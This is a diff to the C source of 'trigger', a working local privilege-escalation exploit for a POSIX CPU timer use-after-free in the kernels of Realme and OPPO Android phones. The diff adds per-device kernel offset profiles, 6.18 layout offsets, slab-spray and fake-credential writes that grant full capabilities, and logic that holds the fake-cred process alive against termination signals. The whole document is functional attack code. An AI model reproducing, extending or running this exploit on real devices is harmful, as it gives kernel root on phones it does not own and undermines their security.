@@ -14,33 +14,13 @@
  */
 
 /*
- * trigger - Realme GT6T (1200 / 1310 / 1320) + Realme GT6 (1310)
- *           + Realme P3 Pro (1310).
+ * trigger - multi-profile CVE-2026-98260 (POSIX CPU timer UAF) exploit for
+ *           supported Realme/OPPO kernels across the 6.1, 6.6 and 6.18
+ *           generations.
  *
- * Targets (auto-selected from uname -r at startup):
- *   gt6t-1200 : Linux 6.1.141-android14-11-o-gf61012bbfa24, 4K pages.
- *   gt6t-1310 : Linux 6.1.157-android14-11-o-g00d81d97d759, 4K pages.
- *   gt6t-1320 : Linux 6.1.157-android14-11-o-g81a959b30460, 4K pages.
- *   gt6-1310  : Linux 6.1.157-android14-11-o-gb97151f644be, 4K pages.
- *               (RMX3851, Realme UI 16.0.5.1310; derived from the shipped
- *               boot.img with tools/derive_profile.py - see PORTING-GT6.md.
- *               Values coincide with gt6t-1320: same GKI Image layout,
- *               different version-hash string. GT6 on 16.0.5.1300 already
- *               matches gt6t-1310 by kernel release, no extra profile needed.)
- *   p3pro-1310: Linux 6.1.157-android14-11-o-ga6a5f9ef684f, 4K pages.
- *               (RMX5032, Realme UI 16.0.5.1310; derived from the shipped
- *               boot.img the same way. Layout is identical to gt6-1310 -
- *               only the version-hash string differs. P3 Pro on 16.0.5.1300
- *               (g00d81d97d759) matches gt6t-1310 by kernel release.)
- * Profiles: vmlinux-to-elf (99,610 / 100,327 kallsyms), capstone disasm.
- * KASLR   : on, 2 MB-aligned.
- *
- * Vulnerability: CVE-2026-98260 (POSIX CPU timer UAF).
- *   Verified NOT fixed in 6.1.157: begin_new_exec still calls
- *   posix_cpu_timers_exit at +0x5ec, i.e. after unshare_files/set_mm_exe_file.
- *   The upstream fix ("exec: Cleanup POSIX timers right after de_thread()")
- *   would place it at ~+0x320. It is not backported to 6.1.y.
- *   The 6.1.141 build is in the same pre-fix state.
+ * Profiles are selected from uname -r; device_match pins profiles that share
+ * one GKI image. Complete profile table is g_profiles[] below.
+ * KASLR is on and 2 MB-aligned.
  *
  * Endgames:
  *   default / shell / verify
@@ -89,17 +69,12 @@
 #define LOCKERS 3
 
 /* ------------------------------------------------------------------ */
-/* GT6T profile                                                        */
+/* Profile definition                                                  */
 /* ------------------------------------------------------------------ */
 struct target_profile
 {
     const char *name;
-    /*
-     * Substring of `uname -r` that selects this profile. Matching is by
-     * strstr() so a trailing build suffix (e.g. "-4k", "-ab123456") still
-     * resolves to the right profile. Keep the full upstream tag here: the
-     * hashes are what pin a profile to one kernel build.
-     */
+    /* Substring of `uname -r`; matched with strstr(). */
     const char *kernel_match;
     unsigned long page_size;
     unsigned int page_shift;
@@ -116,21 +91,11 @@ struct target_profile
     unsigned long long init_groups_static;
     unsigned long long linear_min;
     unsigned long long linear_max;
-    /*
-     * Derived at port time, not in the original guide table:
-     *   task_alloc_site_low21 - [20:0] of the instruction after the
-     *     `bl kmem_cache_alloc_node` in copy_process (KASLR-immune).
-     *   task_alloc_bytes      - task_struct cache size, only a fallback
-     *     (6.1.157 makes this a runtime value).
-     */
+    /* task_alloc_site_low21: KASLR-immune task alloc call site.
+     * task_alloc_bytes: fallback size only. */
     unsigned long long task_alloc_site_low21;
     unsigned long long task_alloc_bytes;
-    /*
-     * Per-build layout and slab constants. 6.1 uses the 4-byte cred uid
-     * layout (cred size 0xb0, task->cred at 0x838, SELinux blob at 8);
-     * 6.6 uses the 8-byte cred uid layout (cred size 0xb8, task->cred at
-     * 0x820, SELinux blob at 0 because selinux is the first cred-blob LSM).
-     */
+    /* Per-build layout and slab constants. */
     const char *kmi;
     unsigned long long timer_alloc;
     unsigned long long cred_req;
@@ -139,31 +104,22 @@ struct target_profile
     unsigned long long off_task_cred;
     unsigned int selinux_cred_off;
     unsigned long long task_alloc_max;
-    /*
-     * Optional: restrict this profile to one device (matched against
-     * `ro.product.device`, prefix match so regional variants work). Used
-     * to give the same kernel build different labels on devices that ship
-     * the same GKI Image (e.g. the 6.1.157-android14-11-o-g00d81d97d759
-     * build is shared by GT6T, GT6 and P3 Pro). NULL matches any device.
-     */
+    /* Optional device prefix pin against ro.product.device or ro.product.model.
+     * NULL matches any device. */
     const char *device_match;
+    /* Zero uses defaults: k_itimer.it 0x78, trace bytes_req/bytes_alloc +0x10/+0x18. */
+    unsigned int k_itimer_it_off;
+    unsigned int trace_req_off;
+    unsigned int trace_alloc_off;
 };
 
-/*
- * Common per-KMI layout and slab constants. 6.1 uses the 4-byte cred uid
- * layout (cred size 0xb0, task->cred at 0x838); 6.6 uses the 8-byte cred
- * uid layout (cred size 0xb8, task->cred at 0x820). In both, selinux is
- * the only LSM with a cred blob, so its blob offset is 0.
- */
+/* Common per-KMI layout and slab constants. */
 #define LAYOUT_6_1 \
     "android14-6.1", 0x108ULL, 0xb0ULL, 0xc0ULL, 4U, 0x838ULL, 0U, 0x16c0ULL
 #define LAYOUT_6_6 \
     "android15-6.6", 0x108ULL, 0xb8ULL, 0xc0ULL, 8U, 0x820ULL, 0U, 0x16c0ULL
 
-/*
- * Build 1200 - Linux 6.1.141-android14-11-o-gf61012bbfa24, 4K pages.
- * (unchanged values from the original working port)
- */
+/* Build 1200 - Linux 6.1.141-android14-11-o-gf61012bbfa24, 4K pages. */
 static const struct target_profile profile_gt6t_1200 = {
     "gt6t-1200",
     "6.1.141-android14-11-o-gf61012bbfa24",
@@ -183,26 +139,13 @@ static const struct target_profile profile_gt6t_1200 = {
     0x12c0ULL,              /* task_alloc_bytes (fixed in this build)   */
     LAYOUT_6_1,
     NULL,                   /* device_match: any device                 */
+    0U, 0U, 0U,             /* k_itimer_it_off, trace offsets: 0 = defaults */
 };
 
 /*
- * Realme GT6T build 1310 - Linux 6.1.157-android14-11-o-g00d81d97d759, 4K pages.
- *
- * do_timer_create+0xa8 (CBZ x0 after BL kmem_cache_alloc) confirmed:
- *   +0x9c mov w1,#0xdc0 (GFP_KERNEL|__GFP_ZERO)
- *   +0xa0 ldr x0,[posix_timers_cache]
- *   +0xa4 bl  kmem_cache_alloc
- *   +0xa8 cbz x0,<err>
- * posix_timers_cache: obj_size=0x108 (init_posix_timers mov w1,#0x108),
- * order-1 slab (8KB), 31 objects.
- * SELINUX_CRED_OFF=0 (selinux is the only cred-blob LSM).
- * CRED_REQ=0xb0 confirmed from cred_init; OFF_TASK_CRED=0x838 confirmed
- * from prepare_creds (ldr x20,[x8,#0x838]).
- * NOTE: CONFIG_GKI_DYNAMIC_TASK_STRUCT_SIZE=y in this build, so the
- * task_struct cache size is a runtime value (arch_task_struct_size);
- * task allocations are matched by call site, size is only a fallback.
- * KASLR is on; link addresses need +slide at runtime.
- * Low-21-bit values are KASLR-immune (slide is 2MB-aligned).
+ * Realme GT6T build 1310 - Linux 6.1.157-android14-11-o-g00d81d97d759.
+ * Timer site do_timer_create+0xa8, k_itimer 0x108, task->cred 0x838, cred 0xb0.
+ * Dynamic task_struct size: match the allocation call site. Pre-fix.
  */
 static const struct target_profile profile_gt6t_1310 = {
     "gt6t-1310",
@@ -223,6 +166,7 @@ static const struct target_profile profile_gt6t_1310 = {
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
     LAYOUT_6_1,
     NULL,                   /* device_match: any device                */
+    0U, 0U, 0U,             /* k_itimer_it_off, trace offsets: 0 = defaults */
 };
 
 static const struct target_profile *g_tgt = &profile_gt6t_1310;
@@ -248,12 +192,6 @@ static char g_kernel[256] = "unknown";
 #define INIT_UCOUNTS_STATIC (g_tgt->init_ucounts_static)
 #define INIT_GROUPS_STATIC (g_tgt->init_groups_static)
 
-/*
- * Per-build layout and slab constants. 6.1 profiles use the 4-byte cred
- * uid layout (cred size 0xb0, task->cred at 0x838, SELinux blob at 8);
- * 6.6 profiles use the 8-byte cred uid layout (cred size 0xb8, task->cred
- * at 0x820, SELinux blob at 0 because selinux is the first cred-blob LSM).
- */
 #define KMI (g_tgt->kmi)
 #define TIMER_ALLOC (g_tgt->timer_alloc)
 #define CRED_REQ (g_tgt->cred_req)
@@ -275,6 +213,10 @@ static char g_kernel[256] = "unknown";
  * KASLR-immune and independent of the dynamic task_struct size.
  */
 #define TASK_ALLOC_SITE_LOW21 (g_tgt->task_alloc_site_low21)
+/* 6.18 uses k_itimer.it 0xe0 and trace offsets +0x18/+0x20. */
+#define KITIMER_IT_OFF (g_tgt->k_itimer_it_off ? g_tgt->k_itimer_it_off : 0x78U)
+#define TRACE_REQ_OFF (g_tgt->trace_req_off ? g_tgt->trace_req_off : 16U)
+#define TRACE_ALLOC_OFF (g_tgt->trace_alloc_off ? g_tgt->trace_alloc_off : 24U)
 #define FULLCAP 0x1ffffffffffULL
 #define SELINUX_SID_KERNEL 1U
 #define FAKE_CRED_OFF 0x18ULL
@@ -307,14 +249,8 @@ static unsigned long long g_child_task;
 static unsigned g_t_page_alloc, g_t_page_free;
 
 /*
- * Per-boot persisted values supplied by the front-end via the environment
- * (FPS_KNOWN_BASE / FPS_KNOWN_SLIDE). The KASLR slide and the direct-map
- * base are constant for a given kernel boot, so a second run in the same
- * boot can skip trace calibration — whose slab-page correlations vanish
- * once posix_timers_cache is warm from a previous fake run. The app only
- * supplies these keyed to the current boot_id, and only after a plant
- * reported pair_base agreement, so a stale/wrong value cannot be used
- * across boots.
+ * Per-boot KASLR facts from FPS_KNOWN_BASE / FPS_KNOWN_SLIDE. The app only
+ * supplies values keyed to the current boot_id after pair_base agreement.
  */
 static int g_known_base;
 
@@ -479,7 +415,7 @@ static int pair_slab_pfn(const unsigned char *b, size_t n, int pid,
     unsigned long long pend[64];
     int np = 0;
 
-    for (size_t i = 8; i + 32 <= n; i += 4)
+    for (size_t i = 8; i + TRACE_ALLOC_OFF + 8 <= n; i += 4)
     {
         if ((int)u32(b, i - 4) != pid)
             continue;
@@ -496,7 +432,8 @@ static int pair_slab_pfn(const unsigned char *b, size_t n, int pid,
             continue;
         }
         if ((u64(b, i) & 0x1fffffULL) != TIMER_SITE_LOW21 ||
-            u64(b, i + 16) != TIMER_ALLOC || u64(b, i + 24) != TIMER_ALLOC)
+            u64(b, i + TRACE_REQ_OFF) != TIMER_ALLOC ||
+            u64(b, i + TRACE_ALLOC_OFF) != TIMER_ALLOC)
             continue;
         {
             unsigned long long ptr = u64(b, i + 8);
@@ -520,7 +457,7 @@ static int scan_timer_allocs(const unsigned char *b, size_t n, int pid,
 {
     int cnt = 0;
 
-    for (size_t i = 8; i + 32 <= n; i += 4)
+    for (size_t i = 8; i + TRACE_ALLOC_OFF + 8 <= n; i += 4)
     {
         unsigned long long site, ptr;
 
@@ -530,8 +467,9 @@ static int scan_timer_allocs(const unsigned char *b, size_t n, int pid,
         if ((site & 0x1fffffULL) != TIMER_SITE_LOW21)
             continue;
         ptr = u64(b, i + 8);
-        if (u64(b, i + 16) != TIMER_ALLOC ||
-            u64(b, i + 24) != TIMER_ALLOC || !is_kernel_ptr(ptr))
+        if (u64(b, i + TRACE_REQ_OFF) != TIMER_ALLOC ||
+            u64(b, i + TRACE_ALLOC_OFF) != TIMER_ALLOC ||
+            !is_kernel_ptr(ptr))
             continue;
         if (!cnt && first_site)
             *first_site = site;
@@ -547,18 +485,17 @@ static int scan_cred_allocs(const unsigned char *b, size_t n, int pid,
 {
     int found = 0;
 
-    for (size_t i = 16; i + 24 <= n; i += 4)
+    for (size_t i = 8; i + TRACE_ALLOC_OFF + 8 <= n; i += 4)
     {
         unsigned long long site, ptr;
 
-        if (u32(b, i - 12) != (unsigned)pid)
+        if (u32(b, i - 4) != (unsigned)pid)
             continue;
-        ptr = u64(b, i);
-        if (!is_kernel_ptr(ptr) || u64(b, i + 8) != CRED_REQ ||
-            u64(b, i + 16) != CRED_ALLOC)
-            continue;
-        site = u64(b, i - 8);
-        if (!is_kernel_ptr(site))
+        site = u64(b, i);
+        ptr = u64(b, i + 8);
+        if (!is_kernel_ptr(site) || !is_kernel_ptr(ptr) ||
+            u64(b, i + TRACE_REQ_OFF) != CRED_REQ ||
+            u64(b, i + TRACE_ALLOC_OFF) != CRED_ALLOC)
             continue;
         if (!found)
         {
@@ -580,7 +517,7 @@ static int scan_task_allocs(const unsigned char *b, size_t n, int pid,
 {
     int found = 0;
 
-    for (size_t i = 8; i + 32 <= n; i += 4)
+    for (size_t i = 8; i + TRACE_ALLOC_OFF + 8 <= n; i += 4)
     {
         unsigned long long site, ptr, req, alloc;
 
@@ -590,19 +527,14 @@ static int scan_task_allocs(const unsigned char *b, size_t n, int pid,
 
         site = u64(b, i);
         ptr = u64(b, i + 8);
-        req = u64(b, i + 16);
-        alloc = u64(b, i + 24);
+        req = u64(b, i + TRACE_REQ_OFF);
+        alloc = u64(b, i + TRACE_ALLOC_OFF);
 
         if (!is_kernel_ptr(ptr))
             continue;
 
-        /*
-         * 6.1 and 6.6 are built with CONFIG_GKI_DYNAMIC_TASK_STRUCT_SIZE,
-         * so the task_struct slab object size is decided at boot and is no
-         * longer the fixed BTF size. Match the allocation call site inside
-         * copy_process (right after `bl kmem_cache_alloc_node`) instead;
-         * keep the size range as a fallback.
-         */
+        /* Dynamic task_struct size: match the allocation call site first,
+         * keeping the size range as a fallback. */
         if ((site & 0x1fffffULL) != TASK_ALLOC_SITE_LOW21 &&
             !task_alloc_size(req) && !task_alloc_size(alloc))
             continue;
@@ -1073,8 +1005,7 @@ static void run_target(void)
 
 static int wait_zombie(pid_t pid, siginfo_t *si)
 {
-    /* 0.2ms x 25000 = bounded 5s wait (was 20s). Healthy zombie
-     * arrival is sub-second; a longer wait only hides a stuck victim. */
+    /* 0.2ms x 25000 = bounded 5s wait for the zombie. */
     struct timespec pause = {.tv_nsec = 200000};
     for (int i = 0; i < 25000; i++)
     {
@@ -1095,9 +1026,26 @@ static long now_ms(void)
     return (long)ts.tv_sec * 1000 + ts.tv_nsec / 1000000;
 }
 
+static void ignore_term_signals(void)
+{
+    signal(SIGHUP, SIG_IGN);
+    signal(SIGTERM, SIG_IGN);
+    signal(SIGINT, SIG_IGN);
+}
+
 static void park_forever(const char *why)
 {
     logf("[!] %s -- parking without reap (zombie held)\n", why);
+    ignore_term_signals();
+    fflush(stdout);
+    for (;;)
+        pause();
+}
+
+static void hold_forever(const char *why)
+{
+    logf("[!] %s -- parked; reboot to clean\n", why);
+    ignore_term_signals();
     fflush(stdout);
     for (;;)
         pause();
@@ -1617,7 +1565,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
     }
 
     {
-        size_t off = (size_t)((V & SLAB_OFF_MASK) + 0x78);
+        size_t off = (size_t)((V & SLAB_OFF_MASK) + KITIMER_IT_OFF);
 
         payload = malloc(SOCKBUF);
         if (!payload)
@@ -1671,7 +1619,8 @@ static void run_plant(unsigned long long target, int tag, int mode,
                 res->retry = 1;
                 return;
             }
-            if (build_payload(payload, off, V + 0x78 + FAKE_CRED_OFF, target) ||
+            if (build_payload(payload, off,
+                              V + KITIMER_IT_OFF + FAKE_CRED_OFF, target) ||
                 cb + CRED_REQ > SLAB_SIZE)
             {
                 logf("[-] plant%d payload out of bounds (off=%#zx); retryable\n",
@@ -1686,8 +1635,10 @@ static void run_plant(unsigned long long target, int tag, int mode,
             c[0] = 0x0000000000000001ULL;
             if (CRED_UID_OFF == 8)
             {
-                /* 6.6 cred: usage is 8 bytes, uid/gid at 0x8, euid at 0x18,
-                 * securebits at 0x28, caps at 0x30..0x50, security at 0x80. */
+                /* 6.6+ cred (6.6 and 6.18 share this layout): usage is 8
+                 * bytes, uid/gid at 0x8, euid at 0x18, securebits at 0x28,
+                 * caps at 0x30..0x50, security at 0x80, user at 0x88,
+                 * user_ns at 0x90, ucounts at 0x98, group_info at 0xa0. */
                 for (int i = 1; i <= 5; i++)
                     c[i] = 0;
                 for (int i = 6; i <= 10; i++)
@@ -1746,8 +1697,9 @@ static void run_plant(unsigned long long target, int tag, int mode,
         logf("[+] plant%d mode=%s V=%#llx node=%#llx fake=%#llx target=%#llx "
              "pfn=%#llx slab=%#llx slide=%#llx recs=%d slab_own=%d "
              "base=%#llx\n",
-             tag, mode == 2 ? "fake" : "zero", V, V + 0x78,
-             mode == 2 ? V + 0x78 + FAKE_CRED_OFF : 0, target,
+             tag, mode == 2 ? "fake" : "zero", V,
+             V + KITIMER_IT_OFF,
+             mode == 2 ? V + KITIMER_IT_OFF + FAKE_CRED_OFF : 0, target,
              pfn, slab_pfn, g_slide, nrec, slab_own, g_base);
     }
 
@@ -1829,8 +1781,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
     long t1 = now_ms();
     int hit = 0;
 
-    /* Healthy bursts hit in 40-450ms. 4s is generous headroom and
-     * keeps a missed burst from stalling the run for 15s/attempt. */
+    /* Healthy bursts hit in 40-450ms; 4s bounds a missed burst. */
     while (!hit && now_ms() - t1 < 4000)
     {
         for (int cpu = 0; cpu < 8 && !hit; cpu++)
@@ -1869,18 +1820,10 @@ static void run_plant(unsigned long long target, int tag, int mode,
          tag, free_seen, hit, now_ms() - t1);
     if (!hit)
     {
-        /*
-         * A missed spray burst means this victim/slab timing did not
-         * land. The zombie must stay held (reaping it would free the
-         * timer in an uncontrolled state), but the stage is retryable
-         * with a fresh victim. Previously this returned without
-         * res->retry, so stage_write() gave up immediately and the
-         * caller parked forever even though a fresh attempt could win.
-         */
+        /* Missed burst: hold the zombie and retry with a fresh victim. */
         logf("[-] plant%d burst missed; holding zombie (retryable)\n", tag);
         g_held++;
-        /* Brief settle before a fresh victim so slab/timer state from
-         * the missed attempt is not immediately re-touched. */
+        /* Brief settle before the next victim. */
         sleep(1);
         res->retry = 1;
         free(payload);
@@ -1889,12 +1832,14 @@ static void run_plant(unsigned long long target, int tag, int mode,
 
     usleep(1000);
     logf("[+] plant%d reaping T=%d node=%#llx mode=%s payload_off=%#zx "
-         "target=%#llx\n", tag, T, V + 0x78, mode == 2 ? "fake" : "zero",
-         (size_t)((V & SLAB_OFF_MASK) + 0x78), target);
+         "target=%#llx\n", tag, T, V + KITIMER_IT_OFF,
+         mode == 2 ? "fake" : "zero",
+         (size_t)((V & SLAB_OFF_MASK) + KITIMER_IT_OFF), target);
     int st = 0;
     waitpid(T, &st, 0);
     logf("[+] plant%d reaped status=%#x\n", tag, st);
-    res->A = mode == 2 ? V + 0x78 + FAKE_CRED_OFF : V + 0x78;
+    res->A = mode == 2 ? V + KITIMER_IT_OFF + FAKE_CRED_OFF
+                       : V + KITIMER_IT_OFF;
     res->ok = 1;
     logf("[+] plant%d write mode=%s target=%#llx\n", tag,
          mode == 2 ? "fake" : "zero", target);
@@ -1981,7 +1926,8 @@ static void run_probe(unsigned char *raw)
             vslab = V & SLAB_MASK;
             logf("[probe] V=%#llx off=%#llx node_off=%#llx fake=%#llx "
                  "mod264=%llu mod256=%llu\n", V, V & SLAB_OFF_MASK,
-                 (V & SLAB_OFF_MASK) + 0x78, (V & SLAB_OFF_MASK) + 0x90,
+                 (V & SLAB_OFF_MASK) + KITIMER_IT_OFF,
+                 (V & SLAB_OFF_MASK) + KITIMER_IT_OFF + FAKE_CRED_OFF,
                  (V & SLAB_OFF_MASK) % 264, (V & SLAB_OFF_MASK) % 256);
             if (pair_slab_pfn(raw, (size_t)n, etid, vslab, &pfn))
                 logf("[probe] pair pfn=%#llx pair_base=%#llx agree=%d\n",
@@ -2116,7 +2062,11 @@ static int wait_child_main(const char *mode)
     if (write(4, &hello, sizeof(hello)) != sizeof(hello))
         _exit(130);
     if (read(3, &ch, 1) != 1)
+    {
+        if (!strcmp(mode, "fake"))
+            hold_forever("fake cred child lost wake pipe");
         _exit(131);
+    }
     close(3);
 
     memset(&rep, 0, sizeof(rep));
@@ -2135,6 +2085,12 @@ static int wait_child_main(const char *mode)
         pid_t w;
         int st = 0;
 
+        /* This process carries the fake in-page cred. Keep it alive and
+         * out of the launcher's process group so normal termination
+         * signals cannot make exit_creds() put/free that cred through
+         * the wrong cache. */
+        (void)setsid();
+        ignore_term_signals();
         logf("[fake] parent uid=%d euid=%d; forking worker\n",
              rep.uid, rep.euid);
         w = fork();
@@ -2146,6 +2102,9 @@ static int wait_child_main(const char *mode)
             uid_t ru = 0, eu = 0, suid = 0;
             int se;
 
+            signal(SIGHUP, SIG_DFL);
+            signal(SIGTERM, SIG_DFL);
+            signal(SIGINT, SIG_DFL);
             errno = 0;
             sg = syscall(SYS_setresgid, 0, 0, 0);
             se = errno;
@@ -2179,7 +2138,9 @@ static int wait_child_main(const char *mode)
         if (w > 0)
             waitpid(w, &st, 0);
         logf("[fake] worker exit=%#x\n", st);
-        _exit(0);
+        /* Never exit after the fake task->cred is installed: exit_creds()
+         * would drop usage to zero and free this non-cred_jar pointer. */
+        hold_forever("fake cred child holding fake task cred");
     }
 
     if (rep.uid != 0 && rep.euid != 0)
@@ -2249,8 +2210,8 @@ static int wait_child_main(const char *mode)
 }
 
 /*
- * Profiles known to this binary, in preference order. Adding a new build is
- * just one more entry: fill in the struct, add it here, rebuild.
+ * Profiles known to this binary. Pinned profiles are matched first.
+ * Verify new profiles with target, probe and leak before fake.
  */
 static const struct target_profile profile_gt6t_1320 = {
     "gt6t-1320",
@@ -2271,25 +2232,11 @@ static const struct target_profile profile_gt6t_1320 = {
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
     LAYOUT_6_1,
     NULL,                   /* device_match: any device                */
+    0U, 0U, 0U,             /* k_itimer_it_off, trace offsets: 0 = defaults */
 };
 /*
- * Realme GT6 (RMX3851) build 1310 - Linux 6.1.157-android14-11-o-gb97151f644be,
- * 4K pages, VA_BITS=39 (from /proc/config.gz).
- *
- * Derived from the shipped boot.img (payload.bin of the 16.0.5.1310 full OTA)
- * with tools/derive_profile.py: kallsyms via vmlinux-to-elf, capstone checks
- * (do_timer_create+0xa8 CBZ after kmem_cache_alloc; init_posix_timers size
- * 0x108; copy_process kmem_cache_alloc_node+0x160; prepare_creds ldr
- * [sp_el0,#0x838] + memmove 0xb0; cred_init cache size 0xb0;
- * begin_new_exec posix_cpu_timers_exit at +0x5ec, i.e. still pre-fix).
- *
- * The profile values coincide with gt6t-1320 above except the release string:
- * GT6 and GT6T ship the same GKI Image layout for this build (verified:
- * _text and every static below match, and the same derivation on GT6
- * 16.0.5.1300 reproduces gt6t-1310 field-for-field). linear_max is widened
- * vs the GT6T profiles because the VA39 direct map starts at
- * 0xffffffc000000000; LINEAR_MAX is only a sanity bound here (the base is
- * majority-voted in plant_base/calibrate_base), so widening is safe.
+ * Realme GT6 (RMX3851) build 1310 - Linux 6.1.157-android14-11-o-gb97151f644be.
+ * Values match gt6t-1320 except the release string. Pre-fix at +0x5ec.
  */
 static const struct target_profile profile_gt6_1310 = {
     "gt6-1310",
@@ -2310,20 +2257,13 @@ static const struct target_profile profile_gt6_1310 = {
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
     LAYOUT_6_1,
     NULL,                   /* device_match: any device                */
+    0U, 0U, 0U,             /* k_itimer_it_off, trace offsets: 0 = defaults */
 };
 
 /*
  * Realme GT6 (RMX3851) Android 17 build 17.0.1.200 -
- *   Linux 6.1.157-android14-11-o-gfa18a61ca1b1, 4K pages.
- *
- * Derived values cross-checked two ways for this exact kernel
- * hash: upstream's gt6t-cos17 profile (boXken/timerROOT_GT6T,
- * derived from the COS17 boot image) and an on-device `survey`
- * run (timer site low21 0x4bc68 req/alloc 0x108 x4096; task site
- * low21 0x1ec72c req/alloc 0x12c0 x64). The earlier clone of
- * gt6-1310 failed probe (recs=0) and leak (site=0): the timer
- * site moved. posix_cpu_timers_exit at begin_new_exec+0x5fc
- * (pre-fix). MUST still pass probe/leak on device before fake.
+ *   Linux 6.1.157-android14-11-o-gfa18a61ca1b1.
+ * Pre-fix at +0x5fc.
  */
 static const struct target_profile profile_gt6_1701 = {
     "gt6-1701",
@@ -2344,17 +2284,13 @@ static const struct target_profile profile_gt6_1701 = {
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
     LAYOUT_6_1,
     NULL,                   /* device_match: any device                */
+    0U, 0U, 0U,             /* k_itimer_it_off, trace offsets: 0 = defaults */
 };
 
 /*
  * Realme P3 Pro (RMX5032) build 1310 -
- *   Linux 6.1.157-android14-11-o-ga6a5f9ef684f, 4K pages.
- *
- * Same derivation as gt6-1310 above, from the RMX5032_16.0.5.1310(EX01)
- * full OTA (payload.bin -> boot.img -> Image). Every field matches
- * profile_gt6_1310 and profile_gt6t_1320 except the release string, which
- * is what the runtime match keys on. begin_new_exec still calls
- * posix_cpu_timers_exit at +0x5ec => pre-fix / vulnerable.
+ *   Linux 6.1.157-android14-11-o-ga6a5f9ef684f.
+ * Values match gt6-1310 except the release string. Pre-fix at +0x5ec.
  */
 static const struct target_profile profile_p3pro_1310 = {
     "p3pro-1310",
@@ -2375,23 +2311,13 @@ static const struct target_profile profile_p3pro_1310 = {
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
     LAYOUT_6_1,
     NULL,                   /* device_match: any device                */
+    0U, 0U, 0U,             /* k_itimer_it_off, trace offsets: 0 = defaults */
 };
 
 /*
  * Realme P4 (RMX5110) Android 16 build 1300 -
- *   Linux 6.1.157-android14-11-o-g27a80b5f4580, 4K pages.
- *
- * Derived with tools/derive_profile.py from the RMX5110_11.C.30_1300
- * (V16.0.0) full OTA: payload.bin -> boot.img (header v4, LZ4-legacy
- * kernel) -> Image. Verified from the image's embedded IKCONFIG:
- * VA_BITS=39, LSM order has integrity immediately before selinux
- * (SELINUX_CRED_OFF 0); cred_init creates the cred cache with size
- * 0xb0 (slab class 0xc0). begin_new_exec calls posix_cpu_timers_exit
- * at +0x6bc => pre-fix / vulnerable. TIMER_ALLOC 0x108,
- * OFF_TASK_CRED 0x838 (same build constants as the other profiles).
- * Offsets differ substantially from gt6/p3pro (different SoC kernel
- * layout) — do not substitute those values. Verify with `target`
- * then `leak` before the first `fake` on hardware.
+ *   Linux 6.1.157-android14-11-o-g27a80b5f4580.
+ * Pre-fix at +0x6bc.
  */
 static const struct target_profile profile_p4_1300 = {
     "p4-1300",
@@ -2412,19 +2338,13 @@ static const struct target_profile profile_p4_1300 = {
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
     LAYOUT_6_1,
     NULL,                   /* device_match: any device                */
+    0U, 0U, 0U,             /* k_itimer_it_off, trace offsets: 0 = defaults */
 };
 
 /*
  * Realme P4 (RMX5110) Android 17 build 17.0.0.100 (EX01C30P01) -
- *   Linux 6.1.157-android14-11-o-ga11e33d2fead, 4K pages.
- *
- * Derived with tools/derive_profile.py from the stock boot.img
- * (header v4, LZ4-legacy kernel). BTF layout: task_struct 0x12c0
- * (max 0x16c0), cred 0xb0 (slab 0xc0), k_itimer 0x108, task->cred
- * 0x838, cred uid offset 4. LSM order has integrity immediately
- * before selinux (SELINUX_CRED_OFF 0). begin_new_exec calls
- * posix_cpu_timers_exit at +0x6ac => pre-fix / vulnerable.
- * Verify with target, then probe, then leak before the first fake.
+ *   Linux 6.1.157-android14-11-o-ga11e33d2fead.
+ * Pre-fix at +0x6ac.
  */
 static const struct target_profile profile_p4_1700 = {
     "p4-1700",
@@ -2445,24 +2365,13 @@ static const struct target_profile profile_p4_1700 = {
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
     LAYOUT_6_1,
     NULL,                   /* device_match: any device                */
+    0U, 0U, 0U,             /* k_itimer_it_off, trace offsets: 0 = defaults */
 };
 
 /*
  * Realme P3 Ultra (Android 16) -
- *   Linux 6.1.157-android14-11-o-gb2e0d6cd47c6, 4K pages.
- *
- * Derived with tools/derive_profile.py from the stock boot.img
- * (boot header v4, LZ4-legacy kernel) for this build. Every field
- * matches profile_p4_1300 exactly except the release string (same
- * MediaTek GKI layout). Verified from the image's embedded
- * IKCONFIG: VA_BITS=39, LSM order has integrity immediately before
- * selinux (SELINUX_CRED_OFF 0); cred_init creates the cred cache
- * with size 0xb0 (slab class 0xc0). begin_new_exec calls
- * posix_cpu_timers_exit at +0x6bc => pre-fix / vulnerable.
- * Label follows the 16.0.5.1310 build numbering shared with the
- * sibling P3-family devices (version string not independently
- * confirmed from device settings).
- * Verify with `target` then `leak` before the first `fake`.
+ *   Linux 6.1.157-android14-11-o-gb2e0d6cd47c6.
+ * Values match p4-1300 except the release string. Pre-fix at +0x6bc.
  */
 static const struct target_profile profile_p3ultra_1310 = {
     "p3ultra-1310",
@@ -2483,21 +2392,13 @@ static const struct target_profile profile_p3ultra_1310 = {
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
     LAYOUT_6_1,
     NULL,                   /* device_match: any device                */
+    0U, 0U, 0U,             /* k_itimer_it_off, trace offsets: 0 = defaults */
 };
 
 /*
  * Realme P3 (RMX5070) build 1310 -
- *   Linux 6.1.157-android14-11-o-g8efbdb60faf9, 4K pages.
- *
- * Derived with tools/derive_profile.py from the stock boot.img of
- * RMX5070_16.0.5.1310(EX01) (boot header v4, uncompressed kernel).
- * Every field matches profile_gt6_1310 / profile_p3pro_1310 except
- * the release string. Verified from the image's embedded IKCONFIG:
- * VA_BITS=39, LSM order has integrity immediately before selinux
- * (SELINUX_CRED_OFF 0); cred_init creates the cred cache with size
- * 0xb0 (slab class 0xc0). begin_new_exec calls
- * posix_cpu_timers_exit at +0x5ec => pre-fix / vulnerable.
- * Verify with `target` then `leak` before the first `fake`.
+ *   Linux 6.1.157-android14-11-o-g8efbdb60faf9.
+ * Values match gt6-1310 except the release string. Pre-fix at +0x5ec.
  */
 static const struct target_profile profile_p3_1310 = {
     "p3-1310",
@@ -2518,18 +2419,12 @@ static const struct target_profile profile_p3_1310 = {
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
     LAYOUT_6_1,
     NULL,                   /* device_match: any device                */
+    0U, 0U, 0U,             /* k_itimer_it_off, trace offsets: 0 = defaults */
 };
 
 /*
